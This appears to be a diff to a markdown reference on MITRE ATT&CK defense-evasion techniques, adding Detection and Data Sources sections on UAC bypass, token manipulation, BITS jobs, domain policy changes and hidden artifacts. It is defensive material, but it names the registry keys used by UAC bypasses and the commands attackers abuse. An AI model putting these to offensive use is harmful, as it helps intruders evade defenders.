@@ -2,6 +2,7 @@ The adversary is trying to avoid being detected.
 
 Defense Evasion consists of techniques that adversaries use to avoid detection throughout their compromise. Techniques used for defense evasion include uninstalling/disabling security software or obfuscating/encrypting data and scripts. Adversaries also leverage and abuse trusted processes to hide and masquerade their malware. Other tactics’ techniques are cross-listed here when those techniques include the added benefit of subverting defenses. 
 
+
 <details><summary>T1548 - Abuse Elevation Control Mechanism</summary>
 
 ---
@@ -10,6 +11,30 @@ Defense Evasion consists of techniques that adversaries use to avoid detection t
 
 Adversaries may circumvent mechanisms designed to control elevate privileges to gain higher-level permissions. Most modern systems contain native elevation control mechanisms that are intended to limit privileges that a user can perform on a machine. Authorization has to be granted to specific users in order to perform tasks that can be considered of higher risk.(Citation: TechNet How UAC Works)(Citation: sudo man page 2018) An adversary can perform several methods to take advantage of built-in control mechanisms in order to escalate privileges on a system.(Citation: OSX Keydnap malware)(Citation: Fortinet Fareit)
 
+</details>
+
+<details><summary>Detection</summary>
+
+Monitor the file system for files that have the setuid or setgid bits set. Also look for any process API calls for behavior that may be indicative of [Process Injection](https://attack.mitre.org/techniques/T1055) and unusual loaded DLLs through [DLL](https://attack.mitre.org/techniques/T1574/001), which indicate attempts to gain access to higher privileged processes. On Linux, auditd can alert every time a user's actual ID and effective ID are different (this is what happens when you sudo).
+
+Consider monitoring for <code>/usr/libexec/security_authtrampoline</code> executions which may indicate that AuthorizationExecuteWithPrivileges is being executed. MacOS system logs may also indicate when AuthorizationExecuteWithPrivileges is being called. Monitoring OS API callbacks for the execution can also be a way to detect this behavior but requires specialized security tooling.
+
+On Linux, auditd can alert every time a user's actual ID and effective ID are different (this is what happens when you sudo). This technique is abusing normal functionality in macOS and Linux systems, but sudo has the ability to log all input and output based on the <code>LOG_INPUT</code> and <code>LOG_OUTPUT</code> directives in the <code>/etc/sudoers</code> file.
+
+There are many ways to perform UAC bypasses when a user is in the local administrator group on a system, so it may be difficult to target detection on all variations. Efforts should likely be placed on mitigation and collecting enough information on process launches and actions that could be performed before and after a UAC bypass is performed. Some UAC bypass methods rely on modifying specific, user-accessible Registry settings. Analysts should monitor Registry settings for unauthorized changes.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  File: File Metadata
+-  File: File Modification
+-  Process: OS API Execution
+-  Process: Process Creation
+-  Process: Process Metadata
+-  User Account: User Account Modification
+-  Windows Registry: Windows Registry Key Modification
 </details>
 
 <details><summary>SPL</summary>
@@ -37,6 +62,28 @@ Adversaries may circumvent mechanisms designed to control elevate privileges to 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> There are many ways to perform UAC bypasses when a user is in the local administrator group on a system, so it may be difficult to target detection on all variations. Efforts should likely be placed on mitigation and collecting enough information on process launches and actions that could be performed before and after a UAC bypass is performed. Monitor process API calls for behavior that may be indicative of [Process Injection](https://attack.mitre.org/techniques/T1055) and unusual loaded DLLs through [DLL](https://attack.mitre.org/techniques/T1574/001), which indicate attempts to gain access to higher privileged processes.
+>> 
+>> Some UAC bypass methods rely on modifying specific, user-accessible Registry settings. For example:
+>> 
+>> * The <code>eventvwr.exe</code> bypass uses the <code>[HKEY_CURRENT_USER]\Software\Classes\mscfile\shell\open\command</code> Registry key.(Citation: enigma0x3 Fileless UAC Bypass)
+>> 
+>> * The <code>sdclt.exe</code> bypass uses the <code>[HKEY_CURRENT_USER]\Software\Microsoft\Windows\CurrentVersion\App Paths\control.exe</code> and <code>[HKEY_CURRENT_USER]\Software\Classes\exefile\shell\runas\command\isolatedCommand</code> Registry keys.(Citation: enigma0x3 sdclt app paths)(Citation: enigma0x3 sdclt bypass)
+>> 
+>> Analysts should monitor these Registry settings for unauthorized changes.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>>-  Process: Process Metadata
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -60,6 +107,18 @@ Adversaries may circumvent mechanisms designed to control elevate privileges to 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Consider monitoring for <code>/usr/libexec/security_authtrampoline</code> executions which may indicate that <code>AuthorizationExecuteWithPrivileges</code> is being executed. MacOS system logs may also indicate when <code>AuthorizationExecuteWithPrivileges</code> is being called. Monitoring OS API callbacks for the execution can also be a way to detect this behavior but requires specialized security tooling.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: OS API Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -85,6 +144,19 @@ Adversaries may circumvent mechanisms designed to control elevate privileges to 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor the file system for files that have the setuid or setgid bits set. Monitor for execution of utilities, like chmod, and their command-line arguments to look for setuid or setguid bits being set.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Metadata
+>>-  File: File Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -112,6 +184,20 @@ Adversaries may circumvent mechanisms designed to control elevate privileges to 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> On Linux, auditd can alert every time a user's actual ID and effective ID are different (this is what happens when you sudo). This technique is abusing normal functionality in macOS and Linux systems, but sudo has the ability to log all input and output based on the <code>LOG_INPUT</code> and <code>LOG_OUTPUT</code> directives in the <code>/etc/sudoers</code> file.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Modification
+>>-  Process: Process Creation
+>>-  Process: Process Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -136,6 +222,19 @@ Adversaries may circumvent mechanisms designed to control elevate privileges to 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Modification
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -165,6 +264,17 @@ Adversaries may circumvent mechanisms designed to control elevate privileges to 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- User Account: User Account Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -190,6 +300,30 @@ Any standard user can use the <code>runas</code> command, and the Windows API fu
 
 </details>
 
+<details><summary>Detection</summary>
+
+If an adversary is using a standard command-line shell, analysts can detect token manipulation by auditing command-line activity. Specifically, analysts should look for use of the <code>runas</code> command. Detailed command-line logging is not enabled by default in Windows.(Citation: Microsoft Command-line Logging)
+
+If an adversary is using a payload that calls the Windows token APIs directly, analysts can detect token manipulation only through careful analysis of user network activity, examination of running processes, and correlation with other endpoint and network behavior. 
+
+There are many Windows API calls a payload can take advantage of to manipulate access tokens (e.g., <code>LogonUser</code> (Citation: Microsoft LogonUser), <code>DuplicateTokenEx</code>(Citation: Microsoft DuplicateTokenEx), and <code>ImpersonateLoggedOnUser</code>(Citation: Microsoft ImpersonateLoggedOnUser)). Please see the referenced Windows API pages for more information.
+
+Query systems for process and thread token information and look for inconsistencies such as user owns processes impersonating the local SYSTEM account.(Citation: BlackHat Atkinson Winchester Token Manipulation)
+
+Look for inconsistencies between the various fields that store PPID information, such as the EventHeader ProcessId from data collected via Event Tracing for Windows (ETW), Creator Process ID/Name from Windows event logs, and the ProcessID and ParentProcessID (which are also produced from ETW and other utilities such as Task Manager and Process Explorer). The ETW provided EventHeader ProcessId identifies the actual parent process.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Active Directory: Active Directory Object Modification
+-  Command: Command Execution
+-  Process: OS API Execution
+-  Process: Process Creation
+-  Process: Process Metadata
+-  User Account: User Account Metadata
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -211,6 +345,22 @@ Any standard user can use the <code>runas</code> command, and the Windows API fu
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> If an adversary is using a standard command-line shell (i.e. [Windows Command Shell](https://attack.mitre.org/techniques/T1059/003)), analysts may detect token manipulation by auditing command-line activity. Specifically, analysts should look for use of the <code>runas</code> command or similar artifacts. Detailed command-line logging is not enabled by default in Windows.(Citation: Microsoft Command-line Logging)
+>> 
+>> If an adversary is using a payload that calls the Windows token APIs directly, analysts may detect token manipulation only through careful analysis of user activity, examination of running processes, and correlation with other endpoint and network behavior.
+>> 
+>> Analysts can also monitor for use of Windows APIs such as <code>CreateProcessWithTokenW</code> and correlate activity with other suspicious behavior to reduce false positives that may be due to normal benign use by users and administrators.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: OS API Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -232,6 +382,22 @@ Any standard user can use the <code>runas</code> command, and the Windows API fu
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> If an adversary is using a standard command-line shell, analysts can detect token manipulation by auditing command-line activity. Specifically, analysts should look for use of the <code>runas</code> command. Detailed command-line logging is not enabled by default in Windows.(Citation: Microsoft Command-line Logging)
+>> 
+>> If an adversary is using a payload that calls the Windows token APIs directly, analysts can detect token manipulation only through careful analysis of user network activity, examination of running processes, and correlation with other endpoint and network behavior.
+>> 
+>> Analysts can also monitor for use of Windows APIs such as <code>LogonUser</code> and <code> SetThreadToken</code> and correlate activity with other suspicious behavior to reduce false positives that may be due to normal benign use by users and administrators.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: OS API Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -255,6 +421,21 @@ Any standard user can use the <code>runas</code> command, and the Windows API fu
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Look for inconsistencies between the various fields that store PPID information, such as the EventHeader ProcessId from data collected via Event Tracing for Windows (ETW), Creator Process ID/Name from Windows event logs, and the ProcessID and ParentProcessID (which are also produced from ETW and other utilities such as Task Manager and Process Explorer). The ETW provided EventHeader ProcessId identifies the actual parent process.(Citation: CounterCept PPID Spoofing Dec 2018)
+>> 
+>> Monitor and analyze API calls to <code>CreateProcess</code>/<code>CreateProcessA</code>, specifically those from user/potentially malicious processes and with parameters explicitly assigning PPIDs (ex: the Process Creation Flags of 0x8XXX, indicating that the process is being created with extended startup information(Citation: Microsoft Process Creation Flags May 2018)). Malicious use of <code>CreateProcess</code>/<code>CreateProcessA</code> may also be proceeded by a call to <code>UpdateProcThreadAttribute</code>, which may be necessary to update process creation attributes.(Citation: Secuirtyinbits Ataware3 May 2019) This may generate false positives from normal UAC elevation behavior, so compare to a system baseline/understanding of normal system activity if possible.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: OS API Execution
+>>-  Process: Process Creation
+>>-  Process: Process Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -276,6 +457,21 @@ Any standard user can use the <code>runas</code> command, and the Windows API fu
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Examine data in user’s SID-History attributes using the PowerShell <code>Get-ADUser</code> cmdlet (Citation: Microsoft Get-ADUser), especially users who have SID-History values from the same domain. (Citation: AdSecurity SID History Sept 2015) Also monitor account management events on Domain Controllers for successful and failed changes to SID-History. (Citation: AdSecurity SID History Sept 2015) (Citation: Microsoft DsAddSidHistory)
+>> 
+>> Monitor for Windows API calls to the <code>DsAddSidHistory</code> function. (Citation: Microsoft DsAddSidHistory)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Active Directory: Active Directory Object Modification
+>>-  Process: OS API Execution
+>>-  User Account: User Account Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -299,6 +495,20 @@ Any standard user can use the <code>runas</code> command, and the Windows API fu
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> If an adversary is using a standard command-line shell, analysts can detect token manipulation by auditing command-line activity. Specifically, analysts should look for use of the <code>runas</code> command. Detailed command-line logging is not enabled by default in Windows.(Citation: Microsoft Command-line Logging)
+>> 
+>> Analysts can also monitor for use of Windows APIs such as <code>DuplicateToken(Ex)</code>, <code> ImpersonateLoggedOnUser </code>, and <code> SetThreadToken </code> and correlate activity with other suspicious behavior to reduce false positives that may be due to normal benign use by users and administrators.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: OS API Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -326,6 +536,24 @@ BITS upload functionalities can also be used to perform [Exfiltration Over Alter
 
 </details>
 
+<details><summary>Detection</summary>
+
+BITS runs as a service and its status can be checked with the Sc query utility (<code>sc query bits</code>).(Citation: Microsoft Issues with BITS July 2011) Active BITS tasks can be enumerated using the [BITSAdmin](https://attack.mitre.org/software/S0190) tool (<code>bitsadmin /list /allusers /verbose</code>).(Citation: Microsoft BITS)
+
+Monitor usage of the [BITSAdmin](https://attack.mitre.org/software/S0190) tool (especially the ‘Transfer’, 'Create', 'AddFile', 'SetNotifyFlags', 'SetNotifyCmdLine', 'SetMinRetryDelay', 'SetCustomHeaders', and 'Resume' command options)(Citation: Microsoft BITS) Admin logs, PowerShell logs, and the Windows Event log for BITS activity.(Citation: Elastic - Hunting for Persistence Part 1) Also consider investigating more detailed information about jobs by parsing the BITS job database.(Citation: CTU BITS Malware June 2016)
+
+Monitor and analyze network activity generated by BITS. BITS jobs use HTTP(S) and SMB for remote connections and are tethered to the creating user and will only function when that user is logged on (this rule applies even if a user attaches the job to a service account).(Citation: Microsoft BITS)
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  Network Traffic: Network Connection Creation
+-  Process: Process Creation
+-  Service: Service Metadata
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -345,6 +573,20 @@ Adversaries may build a container image directly on a host to bypass defenses th
 
 An adversary may take advantage of that <code>build</code> API to build a custom image on the host that includes malware downloaded from their C2 server, and then they may utilize [Deploy Container](https://attack.mitre.org/techniques/T1610) using that custom image.(Citation: Aqua Build Images on Hosts)(Citation: Aqua Security Cloud Native Threat Report June 2021) If the base image is pulled from a public registry, defenses will likely not detect the image as malicious since it’s a vanilla image. If the base image already resides in a local registry, the pull may be considered even less suspicious since the image is already in the environment. 
 
+</details>
+
+<details><summary>Detection</summary>
+
+Monitor for unexpected Docker image build requests to the Docker daemon on hosts in the environment. Additionally monitor for subsequent network communication with anomalous IPs that have never been seen before in the environment that indicate the download of malicious code.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Image: Image Creation
+-  Network Traffic: Network Connection Creation
+-  Network Traffic: Network Traffic Content
+-  Network Traffic: Network Traffic Flow
 </details>
 
 <details><summary>SPL</summary>
@@ -374,6 +616,22 @@ Adversaries may use the information learned from these debugger checks during au
 
 </details>
 
+<details><summary>Detection</summary>
+
+Debugger related system checks will likely occur in the first steps of an operation but may also occur throughout as an adversary learns the environment. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as lateral movement, based on the information obtained. Detecting actions related to debugger identification may be difficult depending on the adversary's implementation and monitoring required. Monitoring for suspicious [Native API](https://attack.mitre.org/techniques/T1106) function calls as well as processes being spawned that gather a variety of system information or perform other forms of Discovery, especially in a short period of time, may aid in detection.
+
+Monitor debugger logs for signs of abnormal and potentially malicious activity.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Application Log: Application Log Content
+-  Command: Command Execution
+-  Process: OS API Execution
+-  Process: Process Creation
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -397,6 +655,21 @@ Sometimes a user's action may be required to open it for deobfuscation or decryp
 
 </details>
 
+<details><summary>Detection</summary>
+
+Detecting the action of deobfuscating or decoding files or information may be difficult depending on the implementation. If the functionality is contained within malware and uses the Windows API, then attempting to detect malicious behavior before or after the action may yield better results than attempting to perform analysis on loaded libraries or API calls. If scripts are used, then collecting the scripts for analysis may be necessary. Perform process and command-line monitoring to detect potentially malicious behavior related to scripts and system utilities such as [certutil](https://attack.mitre.org/software/S0160).
+
+Monitor the execution file paths and command-line arguments for common archive file applications and extensions, such as those for Zip and RAR archive tools, and correlate with other suspicious behavior to reduce false positives from normal user and administrator behavior.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- File: File Modification
+-  Process: Process Creation
+-  Script: Script Execution
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -418,6 +691,21 @@ Containers can be deployed by various means, such as via Docker's <code>create</
 
 </details>
 
+<details><summary>Detection</summary>
+
+Monitor for suspicious or unknown container images and pods in your environment. Deploy logging agents on Kubernetes nodes and retrieve logs from sidecar proxies for application pods to detect malicious activity at the cluster level. In Docker, the daemon log provides insight into remote API calls, including those that deploy containers. Logs for management services or applications used to deploy containers other than the native technologies themselves should also be monitored.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Application Log: Application Log Content
+-  Container: Container Creation
+-  Container: Container Start
+-  Pod: Pod Creation
+-  Pod: Pod Modification
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -437,6 +725,21 @@ Adversaries may directly access a volume to bypass file access controls and file
 
 Utilities, such as `NinjaCopy`, exist to perform these actions in PowerShell.(Citation: Github PowerSploit Ninjacopy) Adversaries may also use built-in or third-party utilities (such as `vssadmin`, `wbadmin`, and [esentutl](https://attack.mitre.org/software/S0404)) to create shadow copies or backups of data from system volumes.(Citation: LOLBAS Esentutl)
 
+</details>
+
+<details><summary>Detection</summary>
+
+Monitor handle opens on drive volumes that are made by processes to determine when they may directly access logical drives. (Citation: Github PowerSploit Ninjacopy)
+
+Monitor processes and command-line arguments for actions that could be taken to copy files from the logical drive and evade common file system protections. Since this technique may also be used through [PowerShell](https://attack.mitre.org/techniques/T1059/001), additional logging of PowerShell scripts is recommended.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  Drive: Drive Access
+-  File: File Creation
 </details>
 
 <details><summary>SPL</summary>
@@ -469,6 +772,23 @@ Adversaries may temporarily modify domain or tenant policy, carry out a maliciou
 
 </details>
 
+<details><summary>Detection</summary>
+
+It may be possible to detect domain policy modifications using Windows event logs. Group policy modifications, for example, may be logged under a variety of Windows event IDs for modifying, creating, undeleting, moving, and deleting directory service objects (Event ID 5136, 5137, 5138, 5139, 5141 respectively). Monitor for modifications to domain trust settings, such as when a user or application modifies the federation settings on the domain or updates domain authentication from Managed to Federated via ActionTypes <code>Set federation settings on domain</code> and <code>Set domain authentication</code>.(Citation: Microsoft - Azure Sentinel ADFSDomainTrustMods)(Citation: Microsoft 365 Defender Solorigate) This may also include monitoring for Event ID 307 which can be correlated to relevant Event ID 510 with the same Instance ID for change details.(Citation: Sygnia Golden SAML)(Citation: CISA SolarWinds Cloud Detection)
+
+Consider monitoring for commands/cmdlets and command-line arguments that may be leveraged to modify domain policy settings.(Citation: Microsoft - Update or Repair Federated domain) Some domain policy modifications, such as changes to federation settings, are likely to be rare.(Citation: Microsoft 365 Defender Solorigate)
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Active Directory: Active Directory Object Creation
+-  Active Directory: Active Directory Object Deletion
+-  Active Directory: Active Directory Object Modification
+-  Application Log: Application Log Content
+-  Command: Command Execution
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -492,6 +812,29 @@ Adversaries may temporarily modify domain or tenant policy, carry out a maliciou
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> It is possible to detect GPO modifications by monitoring directory service changes using Windows event logs. Several events may be logged for such GPO modifications, including:
+>> 
+>> * Event ID 5136 - A directory service object was modified
+>> * Event ID 5137 - A directory service object was created
+>> * Event ID 5138 - A directory service object was undeleted
+>> * Event ID 5139 - A directory service object was moved
+>> * Event ID 5141 - A directory service object was deleted
+>> 
+>> 
+>> GPO abuse will often be accompanied by some other behavior such as [Scheduled Task/Job](https://attack.mitre.org/techniques/T1053), which will have events associated with it to detect. Subsequent permission value modifications, like those to SeEnableDelegationPrivilege, can also be searched for in events associated with privileges assigned to new logons (Event ID 4672) and assignment of user rights (Event ID 4704).
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Active Directory: Active Directory Object Creation
+>>-  Active Directory: Active Directory Object Deletion
+>>-  Active Directory: Active Directory Object Modification
+>>-  Command: Command Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -515,6 +858,22 @@ Adversaries may temporarily modify domain or tenant policy, carry out a maliciou
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor for modifications to domain trust settings, such as when a user or application modifies the federation settings on the domain or updates domain authentication from Managed to Federated via ActionTypes <code>Set federation settings on domain</code> and <code>Set domain authentication</code>.(Citation: Microsoft - Azure Sentinel ADFSDomainTrustMods) This may also include monitoring for Event ID 307 which can be correlated to relevant Event ID 510 with the same Instance ID for change details.(Citation: Sygnia Golden SAML)(Citation: CISA SolarWinds Cloud Detection)
+>> 
+>> Monitor for PowerShell commands such as: <code>Update-MSOLFederatedDomain –DomainName: "Federated Domain Name"</code>, or <code>Update-MSOLFederatedDomain –DomainName: "Federated Domain Name" –supportmultipledomain</code>.(Citation: Microsoft - Update or Repair Federated domain)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Active Directory: Active Directory Object Creation
+>>-  Active Directory: Active Directory Object Modification
+>>-  Application Log: Application Log Content
+>>-  Command: Command Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -540,6 +899,17 @@ Adversaries may abuse absent or weakly configured SPF, SKIM, and/or DMARC polici
 
 </details>
 
+<details><summary>Detection</summary>
+
+None
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Application Log: Application Log Content
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -561,6 +931,18 @@ Guardrails can be used to prevent exposure of capabilities in environments that 
 
 Adversaries may identify and block certain user-agents to evade defenses and narrow the scope of their attack to victims and platforms on which it will be most effective. A user-agent self-identifies data such as a user's software application, operating system, vendor, and version. Adversaries may check user-agents for operating system identification and then only serve malware for the exploitable software while ignoring all other operating systems.(Citation: Trellix-Qakbot)
 
+</details>
+
+<details><summary>Detection</summary>
+
+Detecting the use of guardrails may be difficult depending on the implementation. Monitoring for suspicious processes being spawned that gather a variety of system information or perform other forms of [Discovery](https://attack.mitre.org/tactics/TA0007), especially in a short period of time, may aid in detection.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  Process: Process Creation
 </details>
 
 <details><summary>SPL</summary>
@@ -586,6 +968,18 @@ Adversaries may identify and block certain user-agents to evade defenses and nar
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Detecting the use of environmental keying may be difficult depending on the implementation. Monitoring for suspicious processes being spawned that gather a variety of system information or perform other forms of [Discovery](https://attack.mitre.org/tactics/TA0007), especially in a short period of time, may aid in detection.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -611,6 +1005,18 @@ Adversaries may identify and block certain user-agents to evade defenses and nar
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  Process: OS API Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -636,6 +1042,18 @@ There have also been examples of vulnerabilities in public cloud infrastructure 
 
 </details>
 
+<details><summary>Detection</summary>
+
+Exploitation for defense evasion may happen shortly after the system has been compromised to prevent detection during later actions for for additional tools that may be brought in and used. Detecting software exploitation may be difficult depending on the tools available. Software exploits may not always succeed or may cause the exploited process to become unstable or crash. Also look for behavior on the system that might indicate successful compromise, such as abnormal behavior of processes. This could include suspicious files written to disk, evidence of [Process Injection](https://attack.mitre.org/techniques/T1055) for attempts to hide execution or evidence of Discovery.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Application Log: Application Log Content
+-  Process: Process Creation
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -659,6 +1077,22 @@ Adversaries may also change permissions of symbolic links. For example, malware 
 
 </details>
 
+<details><summary>Detection</summary>
+
+Monitor and investigate attempts to modify ACLs and file/directory ownership. Many of the commands used to modify ACLs and file/directory ownership are built-in system utilities and may generate a high false positive alert rate, so compare against baseline knowledge for how systems are typically used and correlate modification events with other indications of malicious activity where possible.
+
+Consider enabling file/directory permission change auditing on folders containing key binary/configuration files. For example, Windows Security Log events (Event ID 4670) are created when DACLs are modified.(Citation: EventTracker File Permissions Feb 2014)
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Active Directory: Active Directory Object Modification
+-  Command: Command Execution
+-  File: File Metadata
+-  Process: Process Creation
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -680,6 +1114,21 @@ Adversaries may also change permissions of symbolic links. For example, malware 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor and investigate attempts to modify ACLs and file/directory ownership. Many of the commands used to modify ACLs and file/directory ownership are built-in system utilities and may generate a high false positive alert rate, so compare against baseline knowledge for how systems are typically used and correlate modification events with other indications of malicious activity where possible. Commonly abused command arguments include <code>chmod +x</code>, <code>chmod -R 755</code>, and <code>chmod 777</code>.(Citation: 20 macOS Common Tools and Techniques) 
+>> 
+>> Consider enabling file/directory permission change auditing on folders containing key binary/configuration files.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Metadata
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -703,6 +1152,22 @@ Adversaries may also change permissions of symbolic links. For example, malware 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor and investigate attempts to modify DACLs and file/directory ownership. Many of the commands used to modify DACLs and file/directory ownership are built-in system utilities and may generate a high false positive alert rate, so compare against baseline knowledge for how systems are typically used and correlate modification events with other indications of malicious activity where possible.
+>> 
+>> Consider enabling file/directory permission change auditing on folders containing key binary/configuration files. For example, Windows Security Log events (Event ID 4670) are created when DACLs are modified.(Citation: EventTracker File Permissions Feb 2014)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Active Directory: Active Directory Object Modification
+>>-  Command: Command Execution
+>>-  File: File Metadata
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -726,6 +1191,29 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 
 </details>
 
+<details><summary>Detection</summary>
+
+Monitor files, processes, and command-line arguments for actions indicative of hidden artifacts. Monitor event and authentication logs for records of hidden artifacts being used. Monitor the file system and shell commands for hidden attribute usage.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Application Log: Application Log Content
+-  Command: Command Execution
+-  File: File Creation
+-  File: File Metadata
+-  File: File Modification
+-  Firmware: Firmware Modification
+-  Process: OS API Execution
+-  Process: Process Creation
+-  Script: Script Execution
+-  Service: Service Creation
+-  User Account: User Account Creation
+-  User Account: User Account Metadata
+-  Windows Registry: Windows Registry Key Modification
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -745,6 +1233,19 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Creation
+>>-  Process: OS API Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -770,6 +1271,21 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor email clients and applications for suspicious activity, such as missing messages or abnormal configuration and/or log entries.
+>> 
+>> On Windows systems, monitor for creation of suspicious inbox rules through the use of the <code>New-InboxRule</code> and <code>Set-InboxRule</code> PowerShell cmdlets.(Citation: Microsoft BEC Campaign) On MacOS systems, monitor for modifications to the <code>RulesActiveState.plist</code>, <code>SyncedRules.plist</code>, <code>UnsyncedRules.plist</code>, and <code>MessageRules.plist</code> files.(Citation: MacOS Email Rules)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Application Log: Application Log Content
+>>-  Command: Command Execution
+>>-  File: File Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -791,6 +1307,19 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Metadata
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -812,6 +1341,17 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
